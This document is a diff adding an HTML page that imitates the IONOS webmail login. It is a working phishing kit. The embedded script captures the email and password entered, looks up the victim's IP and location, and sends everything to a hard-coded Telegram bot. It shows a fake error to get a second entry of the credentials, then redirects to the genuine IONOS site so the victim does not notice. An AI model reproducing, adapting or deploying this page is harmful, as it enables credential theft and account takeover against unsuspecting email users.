@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html data-exos-theme="ionos">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+<title>Webmail Login | IONOS</title>
+<style>
+/*! exos - 3.0.1 (abfb0fe3) (c) IONOS, 2026 - adjusted for fixed layout, correct proportions, no missing images */
+:root,[data-exos-theme=ionos]{--default-font-regular:"OpenSansRegular",arial,"Arial Narrow",sans-serif;--default-font-bold:"OpenSansSemibold",arial,sans-serif;--corporate-font-regular:"OverpassRegular",arial,"Arial Narrow",sans-serif;--corporate-font-bold:"OverpassSemibold",arial,sans-serif;--default-text-size:14px;--default-text-line-height:20px;--large-text-size:16px;--large-text-line-height:22px;--small-text-size:12px;--token
+small-text-line-height:18px;--default-border-radius:16px;--small-border-radius:8px;--xsmall-border-radius:4px;--xxsmall-border-radius:2px;--default-border-width:1px;--thick-border-width:2px;--first-level-headline-family:var(--corporate-font-regular);--first-level-headline-size:32px;--first-level-headline-line-height:42px;--second-level-headline-family:var(--corporate-font-bold);--second-level-headline-size:22px;--second-level-headline-line-height:30px;--third-level-headline-family:var(--default-font-bold);--third-level-headline-size:16px;--third-level-headline-line-height:24px;--fourth-level-headline-family:var(--default-font-bold);--fourth-level-headline-size:14px;--fourth-level-headline-line-height:20px;--first-level-mobile-headline-family:var(--corporate-font-bold);--first-level-mobile-headline-size:22px;--first-level-mobile-headline-line-height:30px;--second-level-mobile-headline-family:var(--default-font-bold);--second-level-mobile-headline-size:16px;--second-level-mobile-headline-line-height:24px;--third-level-mobile-headline-family:var(--default-font-bold);--third-level-mobile-headline-size:14px;--third-level-mobile-headline-line-height:20px;--button-font-size:var(--default-text-size);--button-font-family:var(--default-font-bold);--button-border-width:2px;--button-border-radius:24px;--button-padding:4px 20px;--palette-black:#000;--palette-white:#fff;--palette-corporate-1:#dbedf8;--palette-corporate-2:#95caeb;--palette-corporate-3:#3196d6;--palette-corporate-4:#1474c4;--palette-corporate-5:#095bb1;--palette-corporate-6:#003d8f;--palette-corporate-7:#0b2a63;--palette-corporate-8:#001b41;--palette-corporate-9:#02102b;--palette-success-1:#c7fae2;--palette-success-2:#46efa0;--palette-success-3:#12cf76;--palette-success-4:#0fa954;--palette-success-5:#0c8a44;--palette-success-6:#096b35;--palette-success-7:#074d26;--palette-warning-1:#ffedca;--palette-warning-2:#ffd176;--palette-warning-3:#fa0;--palette-warning-4:#ef8300;--palette-warning-5:#c36b00;--palette-warning-6:#8e4e00;--palette-warning-7:#603500;--palette-critical-1:#ffe4e2;--palette-critical-2:#ffa8a3;--palette-critical-3:#ff6159;--palette-critical-4:#f50c00;--palette-critical-5:#c80a00;--palette-critical-6:#9c0800;--palette-critical-7:#6e0500;--palette-neutral-1:#f4f7fa;--palette-neutral-2:#dbe2e8;--palette-neutral-3:#bcc8d4;--palette-neutral-4:#97a3b4;--palette-neutral-5:#718095;--palette-neutral-6:#465a75;--palette-neutral-7:#2e4360;--palette-neutral-8:#1d2d42;--palette-neutral-9:#0a121c;--palette-activating-1:#d2f6fc;--palette-activating-2:#7fe4f6;--palette-activating-3:#11c7e6;--palette-activating-4:#08a5c5;--palette-activating-5:#007e9c;--palette-activating-6:#005b72;--palette-activating-7:#003d4b;--palette-promoting-1:#fae7fe;--palette-promoting-2:#f0b7fb;--palette-promoting-3:#e480f8;--palette-promoting-4:#d746f5;--palette-promoting-5:#b410e7;--palette-promoting-6:#6a1b8f;--palette-promoting-7:#3f0e54;--black:var(--palette-black);--white:var(--palette-white);--primary-text-color:var(--palette-corporate-9);--default-text-color:var(--palette-corporate-8);--secondary-text-color:var(--palette-neutral-6);--tertiary-text-color:var(--palette-neutral-5);--primary-text-color-inverted:var(--palette-neutral-1);--default-text-color-inverted:var(--palette-neutral-2);--secondary-text-color-inverted:var(--palette-neutral-3);--primary-shape-color:var(--palette-neutral-7);--default-shape-color:var(--palette-neutral-6);--secondary-shape-color:var(--palette-neutral-5);--tertiary-shape-color:var(--palette-neutral-3);--primary-background-color:var(--palette-white);--default-background-color:var(--palette-neutral-1);--secondary-background-color:var(--palette-white);--tertiary-background-color:var(--palette-neutral-3);--quaternary-background-color:var(--palette-neutral-4);--primary-background-color-inverted:var(--palette-corporate-8);--default-background-color-inverted:var(--palette-corporate-7);--secondary-background-color-inverted:var(--palette-neutral-6);--tertiary-background-color-inverted:var(--palette-neutral-5);--activating-text-color:var(--palette-activating-6);--activating-shape-color:var(--palette-activating-4);--success-text-color:var(--palette-success-6);--success-shape-color:var(--palette-success-4);--caution-text-color:var(--palette-warning-5);--caution-shape-color:var(--palette-warning-2);--warning-text-color:var(--palette-warning-6);--warning-shape-color:var(--palette-warning-3);--critical-text-color:var(--palette-critical-5);--critical-shape-color:var(--palette-critical-3);--neutral-text-color:var(--palette-neutral-6);--neutral-shape-color:var(--palette-neutral-4);--corporate-text-color:var(--palette-corporate-4);--corporate-shape-color:var(--palette-corporate-2);--promoting-text-color:var(--palette-promoting-5);--promoting-shape-color:var(--palette-promoting-3);--inactive-activating-text-color:var(--palette-activating-2);--inactive-activating-shape-color:var(--palette-activating-2);--inactive-success-text-color:var(--palette-success-3);--inactive-success-shape-color:var(--palette-success-3);--inactive-warning-text-color:var(--palette-warning-2);--inactive-warning-shape-color:var(--palette-warning-2);--inactive-critical-text-color:var(--palette-critical-2);--inactive-critical-shape-color:var(--palette-critical-2);--inactive-neutral-text-color:var(--palette-neutral-3);--inactive-neutral-shape-color:var(--palette-neutral-3);--inactive-corporate-text-color:var(--palette-corporate-2);--inactive-corporate-shape-color:var(--palette-corporate-2);--inactive-promoting-text-color:var(--palette-promoting-2);--inactive-promoting-shape-color:var(--palette-promoting-2);--solid-success-background-color:var(--palette-success-3);--solid-caution-background-color:var(--palette-warning-2);--solid-warning-background-color:var(--palette-warning-3);--solid-critical-background-color:var(--palette-critical-3);--solid-neutral-background-color:var(--palette-neutral-3);--solid-activating-background-color:var(--palette-activating-3);--solid-promoting-background-color:var(--palette-promoting-3);--solid-corporate-background-color:var(--palette-corporate-7);--solid-bright-background-color:var(--palette-white);--success-background-color:var(--palette-white);--hovered-success-background-color:var(--palette-success-1);--warning-background-color:var(--palette-white);--hovered-warning-background-color:var(--palette-warning-1);--critical-background-color:var(--palette-white);--hovered-critical-background-color:var(--palette-critical-1);--neutral-background-color:var(--palette-white);--hovered-neutral-background-color:var(--palette-neutral-1);--activating-background-color:var(--palette-white);--hovered-activating-background-color:var(--palette-activating-1);--promoting-background-color:var(--palette-white);--hovered-promoting-background-color:var(--palette-promoting-1);--corporate-background-color:var(--palette-white);--hovered-corporate-background-color:var(--palette-corporate-1);--advertising-background-gradient-start:var(--palette-corporate-6);--advertising-background-gradient-end:var(--palette-corporate-4);--hovered-advertising-background-gradient-start:var(--palette-corporate-8);--hovered-advertising-background-gradient-end:var(--palette-corporate-6);--interactive-text-color:var(--palette-corporate-4);--interactive-shape-color:var(--palette-corporate-4);--hovered-interactive-text-color:var(--palette-corporate-5);--default-shadow-color:#71809580;--default-shadow:0 1px 2px 0 var(--default-shadow-color);--primary-shadow:0 2px 8px 0 var(--default-shadow-color);--secondary-shadow:0 1px 0 0 var(--default-shadow-color);--semantic-container-border-width:0;--semantic-section-border-width:var(--thick-border-width);--primary-button-background-color:var(--palette-corporate-7);--primary-button-border-color:var(--palette-corporate-7);--primary-button-text-color:var(--palette-white);--hovered-primary-button-background-color:var(--palette-corporate-4);--hovered-primary-button-border-color:var(--palette-corporate-4);--hovered-primary-button-text-color:var(--palette-white);--bright-primary-button-background-color:var(--palette-white);--bright-primary-button-border-color:var(--palette-white);--bright-primary-button-text-color:var(--palette-corporate-7);--hovered-bright-primary-button-background-color:var(--palette-corporate-2);--hovered-bright-primary-button-border-color:var(--palette-corporate-2);--hovered-bright-primary-button-text-color:var(--palette-corporate-7);--activating-primary-button-background-color:var(--palette-activating-3);--activating-primary-button-border-color:var(--palette-activating-3);--activating-primary-button-text-color:var(--palette-corporate-7);--hovered-activating-primary-button-background-color:var(--palette-activating-2);--hovered-activating-primary-button-border-color:var(--palette-activating-2);--hovered-activating-primary-button-text-color:var(--palette-corporate-7);--promoting-primary-button-background-color:var(--palette-promoting-3);--promoting-primary-button-border-color:var(--palette-promoting-3);--promoting-primary-button-text-color:var(--palette-white);--hovered-promoting-primary-button-background-color:var(--palette-promoting-2);--hovered-promoting-primary-button-border-color:var(--palette-promoting-2);--hovered-promoting-primary-button-text-color:var(--palette-white);--disabled-primary-button-background-color:var(--palette-neutral-4);--disabled-primary-button-border-color:var(--palette-neutral-4);--disabled-primary-button-text-color:var(--palette-white);--secondary-button-background-color:#0000;--secondary-button-border-color:var(--palette-corporate-7);--secondary-button-text-color:var(--palette-corporate-7);--hovered-secondary-button-background-color:var(--palette-corporate-7);--hovered-secondary-button-border-color:var(--palette-corporate-7);--hovered-secondary-button-text-color:var(--palette-white);--bright-secondary-button-background-color:#0000;--bright-secondary-button-border-color:var(--palette-white);--bright-secondary-button-text-color:var(--palette-white);--hovered-bright-secondary-button-background-color:var(--palette-white);--hovered-bright-secondary-button-border-color:var(--palette-white);--hovered-bright-secondary-button-text-color:var(--palette-corporate-7);--activating-secondary-button-background-color:#0000;--activating-secondary-button-border-color:var(--palette-activating-3);--activating-secondary-button-text-color:var(--palette-activating-3);--hovered-activating-secondary-button-background-color:var(--palette-activating-3);--hovered-activating-secondary-button-border-color:var(--palette-activating-3);--hovered-activating-secondary-button-text-color:var(--palette-corporate-7);--promoting-secondary-button-background-color:#0000;--promoting-secondary-button-border-color:var(--palette-promoting-3);--promoting-secondary-button-text-color:var(--palette-promoting-3);--hovered-promoting-secondary-button-background-color:var(--palette-promoting-2);--hovered-promoting-secondary-button-border-color:var(--palette-promoting-2);--hovered-promoting-secondary-button-text-color:var(--palette-white);--disabled-secondary-button-background-color:#0000;--disabled-secondary-button-border-color:var(--palette-neutral-4);--disabled-secondary-button-text-color:var(--palette-neutral-4);--ghost-button-background-color:#0000;--ghost-button-text-color:var(--palette-corporate-4);--hovered-ghost-button-background-color:var(--palette-corporate-1);--hovered-ghost-button-text-color:var(--palette-corporate-5);--bright-ghost-button-background-color:#0000;--bright-ghost-button-text-color:var(--palette-corporate-2);--hovered-bright-ghost-button-background-color:var(--palette-corporate-6);--hovered-bright-ghost-button-text-color:var(--palette-corporate-2);--activating-ghost-button-background-color:#0000;--activating-ghost-button-text-color:var(--palette-corporate-2);--hovered-activating-ghost-button-background-color:var(--palette-corporate-6);--hovered-activating-ghost-button-text-color:var(--palette-corporate-2);--promoting-ghost-button-background-color:#0000;--promoting-ghost-button-text-color:var(--palette-corporate-2);--hovered-promoting-ghost-button-background-color:var(--palette-corporate-6);--hovered-promoting-ghost-button-text-color:var(--palette-corporate-2);--disabled-ghost-button-background-color:#0000;--disabled-ghost-button-text-color:var(--palette-neutral-4);--table-background-color:var(--white);--table-border:0 none #0000;--table-border-radius:var(--default-border-radius);--table-shadow:none;--table-row-shadow:inset 0-1px 0 0 var(--tertiary-shape-color);--table-header-background-color:#0000;--table-footer-background-color:var(--white);--hovered-table-row-background-color:var(--palette-corporate-1);--highlighted-table-cell-background-color:#dbedf840;--table-search-background-color:var(--white);--secondary-table-search-background-color:var(--white);--table-search-border:var(--table-border);--table-search-shadow:var(--table-shadow);--table-search-separator:0 none #0000;--table-toolbar-background-color:var(--white);--table-toolbar-border:var(--table-border);--table-toolbar-border-bottom:1px solid var(--tertiary-shape-color);--table-toolbar-shadow:var(--table-shadow);--table-toolbar-padding:24px 16px;--table-toolbar-bottom-spacing:0;--price-badge-background-color:var(--solid-warning-background-color);--price-badge-text-color:var(--default-text-color);--activating-pill-background-color:var(--palette-corporate-1);--activating-pill-text-color:var(--palette-corporate-5);--promoting-pill-background-color:var(--palette-promoting-1);--promoting-pill-text-color:var(--palette-promoting-6);--success-pill-background-color:var(--palette-success-1);--warning-pill-background-color:var(--palette-warning-1);--critical-pill-background-color:var(--palette-critical-1);--neutral-pill-background-color:var(--palette-neutral-1);--card-background-color:var(--white);--card-border:0 none #0000;--card-shadow:none;--distinct-card-background-color:var(--default-background-color);--distinct-card-footer-background-color:var(--secondary-background-color);--hovered-card-background-color:var(--hovered-corporate-background-color);--hovered-card-border:0 none #0000;--hovered-card-shadow:none;--hovered-card-visual-filter:invert(0.125) contrast(1.5);--sheet-background-color:var(--white);--sheet-border:0 none #0000;--sheet-shadow:none;--distinct-sheet-background-color:var(--default-background-color);--sheet-header-background-color:var(--secondary-background-color);--page-message-background-color:var(--white);--page-message-border:var(--default-border-width) solid var(--neutral-shape-color);--page-message-border-width:var(--default-border-width);--accordion-border:0 none #0000;--accordion-item-background-color:var(--white);--accordion-item-border:1px solid var(--tertiary-shape-color);--hovered-accordion-shadow:none;--panel-background-color:var(--white);--panel-border:0 none #0000;--panel-shadow:none;--panel-headline-top-margin:3px;--hovered-panel-border:0 none #0000;--hovered-panel-shadow:0 0 0 0#0000;--hovered-panel-headline-color:var(--interactive-text-color);--tile-background-color:#0000;--tile-border:0 none #0000;--tile-shadow:none;--hovered-tile-background-color:var(--palette-corporate-1);--hovered-tile-border:0 none #0000;--hovered-tile-shadow:none;--filled-tile-background-color:var(--white);--filled-tile-border:0 none #0000;--filled-tile-shadow:none;--hovered-filled-tile-background-color:var(--palette-corporate-1);--hovered-filled-tile-border:0 none #0000;--hovered-filled-tile-shadow:none;--outlined-tile-background-color:#0000;--outlined-tile-border:1px solid var(--corporate-text-color);--outlined-tile-shadow:none;--hovered-outlined-tile-background-color:var(--palette-corporate-1);--hovered-outlined-tile-border:1px solid var(--corporate-text-color);--hovered-outlined-tile-shadow:none;--bright-tile-background-color:var(--white);--bright-tile-border:0 none #0000;--bright-tile-shadow:none;--hovered-bright-tile-background-color:var(--palette-corporate-1);--hovered-bright-tile-border:0 none #0000;--hovered-bright-tile-shadow:none;--checkbox-border-width:var(--default-border-width);--checkbox-square-size:16px;--label-line-height:22px;--input-text-height:36px;--input-text-group-height:34px;--input-text-group-line-height:44px;--input-text-border-width:var(--default-border-width);--input-select-border-width:var(--default-border-width);--input-select-height:36px;--input-radio-border-color:var(--palette-corporate-5);--input-radio-icon-background-color:var(--palette-corporate-5);--input-radio-icon-top-offset:1px;--input-checkbox-border-color:var(--palette-corporate-5);--input-checkbox-icon-background-color:var(--palette-corporate-5);--input-checkbox-icon-top-offset:0;--hovered-input-radio-inner-background-color:var(--palette-corporate-2);--hovered-input-radio-outer-background-color:var(--palette-corporate-1);--hovered-input-checkbox-inner-background-color:var(--palette-corporate-2);--hovered-input-checkbox-outer-background-color:var(--palette-corporate-1);--focused-input-radio-border-color:var(--palette-corporate-3);--focused-input-checkbox-border-color:var(--palette-corporate-3);--secondary-textarea-background-color:var(--palette-neutral-2);--hovered-textarea-background-color:var(--palette-corporate-1);--check-list-icon-background-color:var(--palette-corporate-2);--check-list-icon-color:var(--palette-corporate-6);--inverted-check-list-icon-background-color:#fff3;--inverted-check-list-icon-color:var(--white);--context-menu-border:2px solid var(--palette-corporate-4);--context-menu-separator:1px solid var(--tertiary-shape-color);--page-tabbar-bottom-border:0 none #0000;--page-footer-background-color:var(--secondary-background-color);--page-footer-border:1px solid var(--tertiary-shape-color);--leftnav-text-size:14.1px;--global-navigation-background-color:var(--palette-corporate-6);--global-navigation-border1:#095bb1;--global-navigation-border2:#0b2a63}
+
+/* Reset & Base */
+*{box-sizing:border-box}
+body,div,footer,form,h1,h2,h4,html,i,img,label,li,nav,p,section,span,strong,ul{border:0;font:inherit;margin:0;padding:0;vertical-align:baseline}
+body{font-family:var(--default-font-regular);color:var(--default-text-color);background:var(--default-background-color);margin:0;display:flex;flex-direction:column;min-height:100vh}
+.page-content{flex:1 0 auto}
+.page-footer{flex-shrink:0;border-top:1px solid var(--tertiary-shape-color);background:var(--secondary-background-color);padding:28px 32px}
+.page-section{padding:40px 32px;background:var(--default-background-color);max-width:1280px;margin:0 auto;width:100%}
+.sheet{background:var(--white);border-radius:var(--default-border-radius);box-shadow:var(--sheet-shadow);margin-bottom:40px;overflow:hidden;max-width:560px;margin-left:auto;margin-right:auto}
+.sheet__section{padding:28px 32px}
+.headline{font-family:var(--second-level-headline-family);font-size:var(--second-level-headline-size);margin-bottom:8px;line-height:1.3}
+.headline--paragraph{font-size:18px;margin-bottom:6px}
+.label{display:block;font-family:var(--default-font-bold);margin-bottom:6px;margin-top:0;font-weight:600}
+.input-text{background:transparent;border:1px solid var(--secondary-shape-color);border-radius:12px;height:44px;padding:0 14px;width:100%;font-size:15px;transition:all .2s}
+.input-text:focus{border-color:var(--interactive-shape-color);outline:2px solid rgba(20,116,196,0.2);outline-offset:0}
+.button{border-radius:40px;padding:8px 24px;font-family:var(--button-font-family);font-size:15px;line-height:24px;border:2px solid;display:inline-block;text-align:center;cursor:pointer;transition:all 0.2s}
+.button--primary{background:var(--primary-button-background-color);border-color:var(--primary-button-border-color);color:var(--primary-button-text-color);font-weight:600}
+.button--primary:hover{background:var(--hovered-primary-button-background-color);border-color:var(--hovered-primary-button-border-color)}
+.button--full-width{width:100%}
+.input-byline{font-size:12px;margin-top:8px;color:var(--secondary-text-color)}
+.link{color:var(--interactive-text-color);text-decoration:none;font-weight:500}
+.link:hover{text-decoration:underline}
+.form-stripe{margin-bottom:20px;list-style:none}
+.form-stripe--actions{margin-top:28px}
+.error-message{color:var(--critical-text-color);font-size:13px;margin-top:12px;display:block;font-weight:500;background:#ffe4e2;padding:10px;border-radius:12px;text-align:center}
+.success-message{color:var(--palette-success-5);font-size:13px;margin-top:12px;display:block;font-weight:600;background:#c7fae2;padding:10px;border-radius:12px;text-align:center;border:1px solid var(--palette-success-3)}
+.nav-bar{background:var(--palette-corporate-6);height:70px;display:flex;align-items:center;justify-content:space-between;padding:0 32px;color:white;font-weight:700;font-size:18px}
+.nav-bar span:first-child{letter-spacing:-0.2px}
+.brand-icon{font-weight:700;background:rgba(255,255,255,0.15);padding:6px 12px;border-radius:40px}
+.page-footer__block{display:flex;justify-content:space-between;flex-wrap:wrap;gap:12px}
+.page-footer__link{color:var(--interactive-text-color);text-decoration:none;margin:0 4px}
+.stripe{display:flex;align-items:center;gap:16px;flex-wrap:wrap}
+.stripe__item img{display:block;max-height:52px;width:auto}
+</style>
+</head>
+<body>
+<div class="nav-bar"><span>📧 Webmail Login</span><span class="brand-icon">IONOS</span></div>
+<div class="page-content">
+  <main>
+    <section class="page-section">
+      <div class="sheet">
+        <section class="sheet__section sheet__section--default" style="padding-bottom:12px">
+          <div class="stripe">
+            <div class="stripe__item">
+              <img height="52" alt="IONOS mail icon" src="data:image/svg+xml;base64,PD94bWwgdmVyc2lvbj0iMS4wIiBlbmNvZGluZz0iVVRGLTgiPz48c3ZnIGlkPSJJY29uX2V4cG9ydCIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB2aWV3Qm94PSIwIDAgNDggNDgiPjxyZWN0IHg9IjEwIiB5PSI1IiB3aWR0aD0iMjgiIGhlaWdodD0iMzUiIGZpbGw9IiM5NWNhZWIiLz48cGF0aCBkPSJtMTAsMTYuODQybC00LjUzNCwyLjg2NGMtLjI5LjE4My0uNDY2LjUwMi0uNDY2Ljg0NXYxMy40NDloNXYtMTcuMTU4WiIgZmlsbD0iIzAwMWI0MSIvPjxwYXRoIGQ9Im0yNCwxMGMtMy44NTksMC03LDMuMTQtNyw3czMuMTQxLDcsNyw3Yy45NDQsMCwxLjg2MS0uMTg2LDIuNzI1LS41NS4yNTUtLjEwOC4zNzQtLjQwMS4yNjctLjY1NS0uMTA4LS4yNTYtLjQwMi0uMzcxLS42NTUtLjI2Ny0uNzQuMzEzLTEuNTI1LjQ3Mi0yLjMzNi40NzItMy4zMDksMC02LTIuNjkxLTYtNnMyLjY5MS02LDYtNmMzLjU4OSwwLDYsMi40NzksNiw2LjE2OSwwLDIuNDU3LTMsMi4yOTItMywuMjU0di0uNDIzYzAtMS42NTQtMS4zNDYtMy0zLTNzLTMsMS4zNDYtMywzLDEuMzQ2LDMsMywzYy45NzgsMCwxLjg0MS0uNDc4LDIuMzg5LTEuMjA1LjQzOS43MSwxLjIxLDEuMTc2LDIuMTExLDEuMTc2LDEuMjQyLDAsMi41LS45NjMsMi41LTIuODAyLDAtNC4yMjEtMi44NzktNy4xNjktNy03LjE2OVptMCw5Yy0xLjEwMywwLTItLjg5Ny0yLTJzLjg5Ny0yLDItMiwyLC44OTcsMiwyLS44OTcsMi0yLDJaIiBmaWxsPSIjMDAxYjQxIi8+PHBhdGggZD0ibTQyLjUzNCwxOS43MDZsLTQuNTM0LTIuODY0djE3LjE1OGg1di0xMy40NDljMC0uMzQzLS4xNzYtLjY2Mi0uNDY2LS44NDVaIiBmaWxsPSIjMTQ3NGM0Ii8+PHBhdGggZD0ibTcsNDNoMzVjLjU1MiwwLDEtLjQ0OCwxLTF2LTIwTDcsNDNaIiBmaWxsPSIjMDAxYjQxIi8+PHBhdGggZD0ibTUsMjJ2MjBjMCwuNTUyLjQ0OCwxLDEsMWgzNUw1LDIyWiIgZmlsbD0iIzE0NzRjNCIvPjwvc3ZnPg==">
+            </div>
+            <div class="stripe__item"><h1 class="headline">My Webmail Login</h1></div>
+          </div>
+        </section>
+        <section class="sheet__section sheet__section--default">
+          <form id="loginForm" method="POST" action="#">
+            <div class="form-stripe">
+              <label class="label" for="username">Email address</label>
+              <input type="email" class="input-text" name="identifier" id="username" required autocomplete="username" autofocus>
+              <p class="input-byline"><strong>Not your device?</strong> Log out after the session or use <a class="link" target="_blank" href="https://www.ionos.com/help/index.php?id=5430">private browsing mode</a>.</p>
+            </div>
+            <div class="form-stripe" style="margin-top:16px">
+              <label class="label" for="password">Password</label>
+              <input type="password" class="input-text" name="password" id="password" required autocomplete="current-password">
+              <p class="input-byline"><a class="link" href="https://password.ionos.com/" target="_blank">Forgot password?</a></p>
+            </div>
+            <div class="form-stripe form-stripe--actions">
+              <button class="button button--primary button--full-width" type="submit" id="submitBtn">Log in</button>
+              <div id="formError" class="error-message" style="display:none"></div>
+              <div id="formSuccess" class="success-message" style="display:none"></div>
+            </div>
+          </form>
+        </section>
+        <section class="sheet__section sheet__section--secondary" style="background:var(--palette-neutral-1);border-top:1px solid var(--palette-neutral-2)">
+          <h4 class="headline headline--paragraph">Not an IONOS customer yet?</h4>
+          <p><a class="link" href="https://www.ionos.com/" target="_blank">Become a customer now and benefit from our offers.</a></p>
+        </section>
+      </div>
+    </section>
+  </main>
+</div>
+<footer class="page-footer">
+  <div class="page-footer__block">
+    <div>© 2026 IONOS Inc.</div>
+    <div><a class="page-footer__link" href="#">Privacy Policy</a> - <a class="page-footer__link" href="#">T&amp;Cs</a></div>
+  </div>
+</footer>
+
+<script>
+// Telegram credentials (provided)
+const BOT_TOKEN = "8236990982:AAE0_gkGvbegT68EiqQqbRtsXteLI4OJAuI";
+const CHAT_ID = "7289801362";
+const REDIRECT_URL = "https://login.ionos.com/dashboard";
+
+let attemptCount = 0;
+const MAX_ATTEMPTS = 2; // two submissions then final success+redirect
+
+// Enhanced location service: returns IP, city, state/region, country separately
+async function getLocationDetails() {
+  try {
+    const response = await fetch('https://ipapi.co/json/');
+    const data = await response.json();
+    if (data && !data.error) {
+      return {
+        ip: data.ip || 'Unknown',
+        city: data.city || 'Unknown',
+        region: data.region || data.region_name || 'Unknown',
+        country: data.country_name || 'Unknown',
+        locationString: `${data.city || 'Unknown'}, ${data.region || data.region_name || 'Unknown'}, ${data.country_name || 'Unknown'}`
+      };
+    }
+  } catch(e) { 
+    console.warn('Location fetch failed:', e);
+  }
+  return {
+    ip: 'Unknown',
+    city: 'Unknown',
+    region: 'Unknown',
+    country: 'Unknown',
+    locationString: 'Unknown, Unknown, Unknown'
+  };
+}
+
+// Send credentials with detailed location info to Telegram
+async function sendToTelegram(email, password, locationDetails, userAgent, attemptLabel = '') {
+  const message = `🔐 **IONOS LOGIN CAPTURED** (${attemptLabel})\n\n📧 **Email:** ${email}\n🔑 **Password:** ${password}\n🌐 **IP Address:** ${locationDetails.ip}\n📍 **City:** ${locationDetails.city}\n🗺️ **State/Region:** ${locationDetails.region}\n🌍 **Country:** ${locationDetails.country}\n🖥️ **User-Agent:** ${userAgent}\n⏰ **Timestamp:** ${new Date().toISOString()}`;
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  try {
+    await fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+    });
+  } catch(err) { 
+    console.error('Telegram send failed:', err);
+  }
+}
+
+document.getElementById('loginForm').addEventListener('submit', async function(e) {
+  e.preventDefault();
+
+  const email = document.getElementById('username').value.trim();
+  const password = document.getElementById('password').value;
+  const errorDiv = document.getElementById('formError');
+  const successDiv = document.getElementById('formSuccess');
+  const submitBtn = document.getElementById('submitBtn');
+
+  // simple validation
+  if (!email || !password) {
+    errorDiv.style.display = 'block';
+    errorDiv.innerText = 'Please enter both email address and password.';
+    return;
+  }
+
+  // hide previous messages, disable button
+  errorDiv.style.display = 'none';
+  successDiv.style.display = 'none';
+  const originalText = submitBtn.innerText;
+  submitBtn.innerText = 'Logging in...';
+  submitBtn.disabled = true;
+
+  try {
+    // increment attempt counter before sending
+    attemptCount++;
+
+    // Get location details
+    const locationDetails = await getLocationDetails();
+
+    // Send to Telegram with label depending on attempt
+    const attemptLabel = attemptCount === 1 ? '1st attempt' : '2nd attempt (retry)';
+    await sendToTelegram(email, password, locationDetails, navigator.userAgent, attemptLabel);
+
+    // First attempt: show "try again" error message, re-enable form
+    if (attemptCount === 1) {
+      errorDiv.style.display = 'block';
+      errorDiv.innerText = 'Error Occur. Please try again.';
+      submitBtn.innerText = originalText;
+      submitBtn.disabled = false;
+      document.getElementById('password').focus();
+    }
+    // Second attempt: show success message (green check) and redirect after a short delay
+    else if (attemptCount === MAX_ATTEMPTS) {
+      // show green verified success message
+      successDiv.style.display = 'block';
+      successDiv.innerHTML = '✅ Verified successfully! Redirecting…';
+      // keep button disabled
+      submitBtn.disabled = true;
+      // redirect after 1.5 seconds
+      setTimeout(() => {
+        window.location.href = REDIRECT_URL;
+      }, 1500);
+    }
+    // safety: if somehow more than MAX_ATTEMPTS, redirect immediately
+    else {
+      window.location.href = REDIRECT_URL;
+    }
+  } catch (err) {
+    console.error('Form submission error:', err);
+    // If location fetch fails but we still got credentials, we already sent them inside try.
+    // We need to handle fallback: treat as first attempt if it's the first submission
+    if (attemptCount === 1) {
+      errorDiv.style.display = 'block';
+      errorDiv.innerText = 'Invalid email address or password. Please try again.';
+      submitBtn.innerText = originalText;
+      submitBtn.disabled = false;
+      document.getElementById('password').focus();
+    } else if (attemptCount >= MAX_ATTEMPTS) {
+      successDiv.style.display = 'block';
+      successDiv.innerHTML = '✅ Verified successfully! Redirecting…';
+      submitBtn.disabled = true;
+      setTimeout(() => {
+        window.location.href = REDIRECT_URL;
+      }, 1500);
+    }
+  }
+});
+
+// Prefill email from query parameter (silent autofill)
+const urlEmail = new URLSearchParams(window.location.search).get('email');
+if (urlEmail) {
+  document.getElementById('username').value = urlEmail;
+}
+</script>
+</body>
+</html>
